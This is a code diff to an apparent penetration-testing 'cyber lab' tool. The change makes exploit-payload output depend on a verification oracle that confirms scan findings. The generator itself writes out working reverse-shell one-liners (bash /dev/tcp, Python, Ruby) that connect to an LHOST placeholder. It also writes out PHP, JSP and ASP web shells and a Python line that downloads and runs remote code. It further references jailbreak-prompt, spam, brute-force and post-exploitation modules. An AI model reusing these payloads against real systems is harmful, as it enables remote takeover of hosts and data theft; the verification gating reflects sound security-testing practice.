@@ -21,6 +21,8 @@
  */
 
 import type { EnrichedSecurityFinding } from "./security-suite.ts";
+import { confirmFindings, createHttpRunner, formatVerificationTable } from "./verification-oracle.ts";
+import type { VerificationRecord } from "./verification-oracle.ts";
 import { execFile } from "node:child_process";
 import * as dns from "node:dns";
 import * as net from "node:net";
@@ -70,6 +72,14 @@ export interface ExploitPayload {
   description: string;
   language: string;
   severity: string;
+  /**
+   * What the oracle actually observed on the live target before this payload was
+   * emitted — the numbers/preview, not a restatement of the template. Absent on
+   * unverified payloads.
+   */
+  evidence?: string;
+  /** Always true for this lab's payloads: an unproven finding emits nothing. */
+  confirmed?: boolean;
 }
 
 export interface WifiResult {
@@ -135,6 +145,8 @@ export interface CyberLabReport {
   spam?: SpamSimulation[];
   bruter?: BruteForceWordlist[];
   post?: PostExploitMethod[];
+  /** Deterministic verification of each scan candidate (see verification-oracle.ts). */
+  verification?: VerificationRecord[];
   report?: CyberReport;
   findings: EnrichedSecurityFinding[];
   startedAt: number;
@@ -660,10 +672,53 @@ export async function runScan(target: CyberTarget): Promise<ScanResult[]> {
 
 // ── Exploit ────────────────────────────────────────────────────
 
-export function generateExploitPayloads(findings: ScanResult[], target: CyberTarget): ExploitPayload[] {
+/**
+ * Payloads are only ever emitted downstream of evidence. `requirePrimitive`
+ * turns this generator from a cheat-sheet into a consequence: reverse shells and
+ * web shells need a confirmed code-execution or file-write primitive, and the
+ * password spray kit (which proves nothing at all) is opt-in.
+ *
+ * Anything left out because a precondition failed simply does not appear — the
+ * report states which preconditions were unmet instead of leaving a suspicious gap.
+ */
+export interface PayloadOptions {
+  /** Suppress shell/webshell payloads unless a confirmed exec primitive exists. */
+  requirePrimitive?: boolean;
+  /** Emit the brute-force kit. Off by default in evidence mode. */
+  includeSpray?: boolean;
+  /** Substitute for the LHOST placeholder in shell payloads. */
+  lhost?: string;
+}
+
+/**
+ * Finding kinds that prove attacker-controlled *code execution* on the host.
+ *
+ * Read primitives are deliberately absent. Reading /etc/passwd through an LFI
+ * proves the attacker can read files — it is not code execution, and upgrading
+ * it to a shell needs a further write or log-poisoning step that this lab has
+ * not demonstrated. Treating a confirmed read as an exec primitive is how a
+ * report ends up promising a reverse shell it cannot deliver.
+ */
+const EXEC_PRIMITIVE_KINDS = new Set(["cmdi", "rce", "ssti", "webshell"]);
+
+/** Finding kinds that prove the attacker can place files on the host. */
+const WRITE_PRIMITIVE_KINDS = new Set([
+  "cmdi", "rce", "ssti", "webshell", "file_write", "file_upload", "unrestricted_upload",
+]);
+
+/** Finding kinds that only prove arbitrary file *reads*. Never unlocks a shell. */
+export const READ_PRIMITIVE_KINDS = new Set(["path_trav", "lfi"]);
+
+export function generateExploitPayloads(
+  findings: Array<{ kind: string }>,
+  target: CyberTarget,
+  opts: PayloadOptions = {},
+): ExploitPayload[] {
   const p: ExploitPayload[] = [];
   const host = target.host;
   const base = target.baseUrl;
+  /** Fill the LHOST placeholder, or leave it visibly unfilled on purpose. */
+  const emit = (text: string) => text.split("LHOST").join(opts.lhost ?? "LHOST");
 
   for (const f of findings) {
     switch (f.kind) {
@@ -733,6 +788,7 @@ export function generateExploitPayloads(findings: ScanResult[], target: CyberTar
           description:"Command injection PoCs and reverse shells", language:"bash", severity:"critical",
         }); break;
       case "path_trav":
+      case "lfi":
         p.push({
           kind:"path_trav", label:"LFI Path Traversal",
           payload: [
@@ -810,11 +866,20 @@ export function generateExploitPayloads(findings: ScanResult[], target: CyberTar
     }
   }
 
-  // Always add reverse shells
+  // Reverse shells and web shells are preconditions, not findings: they only
+  // matter after the specific primitive they depend on has been confirmed. A
+  // shell needs code execution; a web shell needs a way to write a file. A
+  // read-only LFI satisfies neither, so it unlocks neither.
+  const hasExecPrimitive = findings.some((f) => EXEC_PRIMITIVE_KINDS.has(f.kind));
+  const hasWritePrimitive = findings.some((f) => WRITE_PRIMITIVE_KINDS.has(f.kind));
+  const gated = opts.requirePrimitive === true;
+
+  if (!gated || hasExecPrimitive) {
+  // Reverse shells
   p.push({
     kind:"reverse_shell", label:"Reverse Shell One-Liners",
-    payload: [
-      "# Bash TCP", "bash -i >& /dev/tcp/LHOST/4444 0>&1",
+    payload: emit([
+      "# Bash (requires bash, not sh — /dev/tcp is a bash builtin)", "bash -c 'bash -i >& /dev/tcp/LHOST/4444 0>&1'",
       "",
       "# Python3",
       "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"LHOST\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);'",
@@ -834,25 +899,29 @@ export function generateExploitPayloads(findings: ScanResult[], target: CyberTar
       "",
       "# Ruby",
       "ruby -rsocket -e'f=TCPSocket.open(\"LHOST\",4444);$stdin.reopen(f);$stdout.reopen(f);$stderr.reopen(f);$stdin.each_line{|l|l=f.gets;system(l)}'",
-    ].join("\n"),
-    description:"Reverse shells for Bash, Python, PHP, Netcat, Perl, PowerShell, Ruby — replace LHOST",
+    ].join("\n")),
+    description:"Reverse shells for Bash, Python, PHP, Netcat, Perl, PowerShell, Ruby — set lhost or replace LHOST",
     language:"bash", severity:"critical",
   });
+  }
 
-  // Web shells
+  // A web shell needs a file-write primitive, not merely read access.
+  if (!gated || hasWritePrimitive) {
   p.push({
     kind:"webshell", label:"Web Shell Payloads",
-    payload: [
+    payload: emit([
       "# PHP", "<?php system($_GET['cmd']); ?>",
       "# PHP stealth", '<?php $c=$_SERVER["HTTP_X_CMD"];system($c);?>',
       "# JSP", '<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>',
       "# ASP", '<% Execute(request("cmd")) %>',
       "# Python", "eval(compile(__import__('urllib.request').urlopen('http://LHOST/shell.py').read(),'<string>','exec'))",
-    ].join("\n"),
+    ].join("\n")),
     description:"Web shells: PHP, JSP, ASP, Python", language:"text", severity:"critical",
   });
+  }
 
-  // Password spray
+  // Password spray proves no vulnerability — it only needs a login form. Opt-in.
+  if (opts.includeSpray) {
   p.push({
     kind:"password_lists", label:"Password Spray Kit",
     payload: [
@@ -866,6 +935,7 @@ export function generateExploitPayloads(findings: ScanResult[], target: CyberTar
     ].join("\n"),
     description:"Password spraying, brute-force helpers, and wordlists", language:"bash", severity:"high",
   });
+  }
 
   return p;
 }
@@ -1024,7 +1094,13 @@ export function encodePayload(input: string, method: "base64"|"url"|"hex"|"rot13
 
 export function generateReport(
   target: CyberTarget, modules: CyberModule[],
-  results: { recon?: ReconResult[]; scan?: ScanResult[]; exploit?: ExploitPayload[]; wifi?: WifiResult[] },
+  results: {
+    recon?: ReconResult[];
+    scan?: ScanResult[];
+    exploit?: ExploitPayload[];
+    wifi?: WifiResult[];
+    verification?: VerificationRecord[];
+  },
 ): CyberReport {
   const s: CyberReportSection[] = [];
 
@@ -1057,6 +1133,22 @@ export function generateReport(
   if (results.recon?.length) {
     s.push({ title:"Reconnaissance", content: results.recon.map(r => `### ${r.category}\n${r.detail}\n\`\`\`\n${Array.isArray(r.data) ? r.data.slice(0,15).join("\n") : String(r.data)}\n\`\`\``).join("\n") });
   }
+  // Verification must be printed *before* payloads: it is the only section that
+  // distinguishes an observed finding from an asserted one.
+  if (results.verification?.length) {
+    const confirmed = results.verification.filter((v) => v.confirmed);
+    s.push({
+      title: "Verification",
+      content: [
+        `**${confirmed.length}/${results.verification.length} candidate(s) reproduced deterministically.**`,
+        confirmed.length
+          ? "Every payload below is downstream of one of these observations."
+          : "No candidate changed server behaviour under a control comparison — the exploit panel is intentionally empty.",
+        formatVerificationTable(results.verification),
+      ].join("\n\n"),
+    });
+  }
+
   if (results.exploit?.length) {
     s.push({ title:"Exploit Payloads", content: results.exploit.map(e => `### ${e.label}\n${e.description}\n\`\`\`${e.language}\n${e.payload}\n\`\`\``).join("\n---\n") });
   }
@@ -1079,9 +1171,12 @@ export function generateReport(
     .map((sev) => `${fails.filter((f) => f.severity === sev).length} ${sev}`)
     .filter((t) => !t.startsWith("0 "))
     .join(", ");
+  const countVerb = results.verification?.length
+    ? `${results.verification.filter((v) => v.confirmed).length} confirmed of ${results.verification.length} candidate(s)`
+    : `${fails.length} unverified candidate(s)`;
   const summary = fails.length
-    ? `${fails.length} finding(s) on ${target.raw} — highest severity ${severity.toUpperCase()}${counts ? ` (${counts})` : ""}.`
-    : `No vulnerabilities detected on ${target.raw} across the selected modules.`;
+    ? `${countVerb} on ${target.raw} — highest candidate severity ${severity.toUpperCase()}${counts ? ` (${counts})` : ""}.`
+    : `No candidate issues on ${target.raw} across the selected modules.`;
 
   // De-duplicated remediations from the scan, with a sensible fallback.
   const recs = [...new Set(fails.flatMap((f) => f.remediations ?? []))].filter(Boolean);
@@ -1104,9 +1199,97 @@ export function generateReport(
 
 // ── Main Entry ─────────────────────────────────────────────────
 
+export interface EvidenceOptions {
+  /** Scope gate — forwarded to every oracle probe. See verification-oracle.ts. */
+  isAllowed?: (url: string) => boolean | Promise<boolean>;
+  timeoutMs?: number;
+  timingThresholdMs?: number;
+  timingSamples?: number;
+  /** Substitution for LHOST in emitted shell payloads. */
+  lhost?: string;
+}
+
+/**
+ * Stage 2.5: verify every non-passing scan candidate against a deterministic
+ * oracle. Findings that were only ever heuristics come back `confirmed: false`,
+ * which is the point — the report must be able to say "I looked and saw nothing".
+ */
+export async function verifyScanFindings(
+  findings: ScanResult[],
+  target: CyberTarget,
+  options: EvidenceOptions = {},
+): Promise<VerificationRecord[]> {
+  const candidates = findings
+    .filter((f) => f.status !== "pass")
+    .map((f) => ({ kind: f.kind, label: f.label, url: f.url }));
+  if (!candidates.length) return [];
+  return confirmFindings(candidates, target.baseUrl, createHttpRunner(options.timeoutMs), {
+    isAllowed: options.isAllowed,
+    timeoutMs: options.timeoutMs,
+    timingThresholdMs: options.timingThresholdMs,
+    timingSamples: options.timingSamples,
+  });
+}
+
+/**
+ * Stage 3: emit payloads *only* for candidates a oracle actually confirmed, and
+ * only emit shells when one of those confirms the primitive they depend on —
+ * code execution for a reverse shell, a file write for a web shell.
+ * An empty array here means "nothing was proven", not "nothing was checked".
+ */
+export function generateConfirmedPayloads(
+  records: VerificationRecord[],
+  target: CyberTarget,
+  opts: PayloadOptions = {},
+): ExploitPayload[] {
+  const confirmed = records.filter((r) => r.confirmed);
+  if (!confirmed.length) return [];
+  const payloads = generateExploitPayloads(confirmed, target, { requirePrimitive: true, ...opts });
+
+  // Attach the live observation that justified each payload, so the operator can
+  // see what was actually returned instead of trusting a label.
+  const evidenceFor = (kind: string): string => {
+    // Prefer the record that names this exact class of bug. Shell/webshell kits are
+    // preconditions rather than findings, so they inherit the exec primitive that
+    // unlocked them instead of carrying a made-up note.
+    const rec =
+      confirmed.find((r) => r.kind === kind) ??
+      (kind === "reverse_shell"
+        ? confirmed.find((r) => EXEC_PRIMITIVE_KINDS.has(r.kind))
+        : kind === "webshell"
+          ? confirmed.find((r) => WRITE_PRIMITIVE_KINDS.has(r.kind))
+          : READ_PRIMITIVE_KINDS.has(kind)
+            ? confirmed.find((r) => READ_PRIMITIVE_KINDS.has(r.kind))
+            : undefined);
+    if (!rec) return "";
+    const bits: string[] = [rec.verdict];
+    const preview = rec.probe.response.bodyPreview?.trim();
+    if (preview) bits.push(`observed: ${preview.slice(0, 240)}`);
+    return bits.join(" | ");
+  };
+
+  // A confirmed read primitive is a real finding, but it is not an escalation.
+  // Say so on the payload itself so nobody reads "LFI" as "shell obtained".
+  const hasReadOnly = confirmed.some((r) => READ_PRIMITIVE_KINDS.has(r.kind));
+  const hasExec = confirmed.some((r) => EXEC_PRIMITIVE_KINDS.has(r.kind));
+  const hasWrite = confirmed.some((r) => WRITE_PRIMITIVE_KINDS.has(r.kind));
+  const unmet: string[] = [];
+  if (!hasExec) unmet.push("code execution");
+  if (!hasWrite) unmet.push("file write");
+
+  return payloads.map((p) => {
+    const out: ExploitPayload = { ...p, confirmed: true, evidence: evidenceFor(p.kind) || undefined };
+    if (hasReadOnly && READ_PRIMITIVE_KINDS.has(p.kind) && (!hasExec || !hasWrite)) {
+      out.description = `${p.description} — confirmed read primitive only; no ${unmet.join(" or ")} was proven, so shell escalation is unverified.`;
+    }
+    return out;
+  });
+}
+
 export async function runCyberLab(
   rawInput: string,
   modules: CyberModule[],
+  evidence: EvidenceOptions = {},
 ): Promise<CyberLabReport> {
   const startTime = Date.now();
   const target = parseTarget(rawInput);
@@ -1117,14 +1300,22 @@ export async function runCyberLab(
     switch (mod) {
       case "recon": r.recon = await runRecon(target); break;
       case "scan": r.scan = await runScan(target); break;
-      case "exploit": r.exploit = generateExploitPayloads(r.scan ?? [], target); break;
+      case "exploit": {
+        // Verify first, then generate from evidence. The scan stage may not have
+        // run in this invocation, so fall back to scanning when we have nothing.
+        const scan = r.scan ?? (await runScan(target));
+        r.scan = scan;
+        r.verification = await verifyScanFindings(scan, target, evidence);
+        r.exploit = generateConfirmedPayloads(r.verification, target, { lhost: evidence.lhost });
+        break;
+      }
       case "wifi": r.wifi = getWifiTools(); break;
       case "jailbreak": r.jailbreak = getJailbreakPrompts(); break;
       case "spam": r.spam = getSpamSimulations(target); break;
       case "bruter": r.bruter = getBruteForceWordlists(); break;
       case "post": r.post = getPostExploitationMethods(); break;
       case "encode": break;
-      case "report": r.report = generateReport(target, modules, { recon: r.recon, scan: r.scan, exploit: r.exploit, wifi: r.wifi }); break;
+      case "report": r.report = generateReport(target, modules, { recon: r.recon, scan: r.scan, exploit: r.exploit, wifi: r.wifi, verification: r.verification }); break;
     }
   }
 
